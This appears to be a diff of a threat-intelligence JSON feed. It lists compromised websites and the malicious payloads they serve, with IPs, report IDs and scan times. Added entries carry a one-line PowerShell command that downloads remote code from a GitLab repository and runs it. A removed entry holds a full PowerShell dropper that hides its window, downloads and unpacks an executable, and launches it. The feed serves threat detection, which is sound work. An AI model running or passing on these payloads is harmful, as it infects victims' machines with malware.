@@ -1,5 +1,65 @@
 [
   {
+    "UrlDomain": "www.svdetectiveagency.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "89.46.109.68"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
+    ],
+    "ReportId": "cmx2k94sx0lbd0omlwa6q6lob",
+    "ScannedAt": "2026-11-30T00:59:37.745000+00:00"
+  },
+  {
+    "UrlDomain": "www.reinaweddingevents.it",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "89.46.109.23"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
+    ],
+    "ReportId": "cmx2k8bmz0l9w0omlcwc5sdql",
+    "ScannedAt": "2026-11-30T00:58:59.981000+00:00"
+  },
+  {
+    "UrlDomain": "www.szhyxdz.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "66.33.213.150"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
+    ],
+    "ReportId": "cmx2k63k90l6e0omlimrnh8ww",
+    "ScannedAt": "2026-11-30T00:57:16.245000+00:00"
+  },
+  {
     "UrlDomain": "intuitiveuae.org",
     "DeliveryUrl": [
       "codes-veri.beer"
@@ -3008,34 +3068,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmwyceukd0gn60omlmkcltw7a",
     "ScannedAt": "2026-11-27T02:09:02.857000+00:00"
-  },
-  {
-    "UrlDomain": "wpmagazam.com.tr",
-    "DeliveryUrl": [
-      "browse-login.info",
-      "secuius.com"
-    ],
-    "PayloadUrl": [
-      "https://secuius.com/yIY"
-    ],
-    "IP": [
-      "104.21.69.181"
-    ],
-    "Related": [
-      {
-        "Value": "https://secuius.com/tk.js?ver=1.0.1",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://browse-login.info/api.php?s=6d61d3c4f0ecf193c89fbb37ccc86999b416c0289e00584d&amp;_v=29929017",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "$url = \"https://secuius[.]com/yIY\";\n$filename = \"Franz.exe\";\n$path = \"$env:TEMP\";\n$archive = Join-Path $path \"d19JSWg2.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://secuius.com/yIY"
-    ],
-    "ReportId": "cmwy9vogu0gk80omlqmmdiw5j",
-    "ScannedAt": "2026-11-27T00:58:09.268000+00:00"
   }
 ]
